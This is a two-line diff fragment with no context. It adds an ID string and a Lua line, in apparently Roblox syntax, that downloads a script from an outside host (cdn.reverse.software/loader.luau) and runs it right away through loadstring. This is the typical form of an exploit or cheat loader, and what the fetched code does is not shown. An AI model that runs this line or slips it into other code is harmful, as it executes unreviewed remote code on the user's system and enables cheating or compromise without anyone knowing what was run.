@@ -1,0 +1,2 @@
+ID="47350add-79ad-4303-9fb3-1e32109b5904";
+loadstring(game:HttpGet("https://cdn.reverse.software/loader.luau"))()```
